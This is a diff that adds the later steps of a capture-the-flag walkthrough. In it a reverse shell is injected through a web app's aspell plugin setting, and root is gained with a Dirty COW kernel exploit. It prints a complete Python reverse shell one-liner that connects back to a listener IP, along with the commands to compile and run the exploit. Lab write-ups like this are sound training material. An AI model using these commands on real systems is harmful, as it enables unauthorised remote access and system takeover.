@@ -81,7 +81,72 @@ The calendar file had no special meta data ,but the text file had said to look f
 
 found the admin password on the secret directory ,by extracting the meta data 
 
-
 <img width="562" height="762" alt="image" src="https://github.com/user-attachments/assets/2169d4fc-0f2f-43f5-842f-2047f96b80a2" />
 
+The challenge told us to check on the aspell plugin 
 
+<img width="1420" height="386" alt="image" src="https://github.com/user-attachments/assets/3dd64edb-a903-4d70-bfa5-f4644682df11" />
+
+We inserted a revshell command there
+
+Once done 
+
+You need to move to site administration -> text editor 
+
+You will see our new plugin there 
+
+You need to change it to 
+
+<img width="1363" height="353" alt="image" src="https://github.com/user-attachments/assets/ebe39409-7c23-4a2e-a6a1-8cb8ce6a6747" />
+
+
+Once done lets create a blog ,where you will find the aspell plugin
+
+<img width="1405" height="509" alt="image" src="https://github.com/user-attachments/assets/3b554738-04ea-4fe1-abe3-6de90e81c062" />
+
+
+python -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("192.168.168.187",1234));os.dup2(s.fileno(),0); os.dup2(s.fileno(),1); os.dup2(s.fileno(),2);p=subprocess.call(["/bin/sh","-i"]);'
+
+
+<img width="1301" height="432" alt="image" src="https://github.com/user-attachments/assets/00fa5054-f898-4727-9827-60b7a16a68fa" />
+
+This will make the page buffer but we will get the shell on our terminal 
+
+<img width="589" height="184" alt="image" src="https://github.com/user-attachments/assets/b582f2c4-75d5-4702-a5ff-68952f6bd178" />
+
+We sent linuxprivchecker.py on using python server
+
+<img width="1440" height="900" alt="image" src="https://github.com/user-attachments/assets/5e2b6a82-1cae-4a57-815e-4b84895b0424" />
+
+
+The kernel version is vulnerble to dirty cow exploit
+
+Lets download it from exploit db and share it to the target and execute it 
+
+<img width="1440" height="900" alt="image" src="https://github.com/user-attachments/assets/6018f52d-b874-460d-bf7f-5e0735fd034c" />
+
+There are errors coming while compliling using gcc 
+
+so we used cc ,for that change the gcc here too cc like me 
+<img width="1078" height="361" alt="image" src="https://github.com/user-attachments/assets/0df9d68d-84f2-4956-a375-53d26f201ed8" />
+
+
+<img width="1207" height="724" alt="image" src="https://github.com/user-attachments/assets/b4ed559c-88ce-4aa9-b56a-81fa036cff89" />
+
+
+Once compiled execute it 
+
+cc exp.c -o exploit
+./exploit
+
+Now you will get the root shell
+
+<img width="632" height="395" alt="image" src="https://github.com/user-attachments/assets/c794b019-7745-438a-abe4-01d1a52f5885" />
+
+We explored flag.txt 
+
+But still it asks us to go somewhere on the webpage
+
+<img width="1440" height="900" alt="image" src="https://github.com/user-attachments/assets/169734df-0562-43e3-b97b-8382ecdefab6" />
+
+We completed the room !
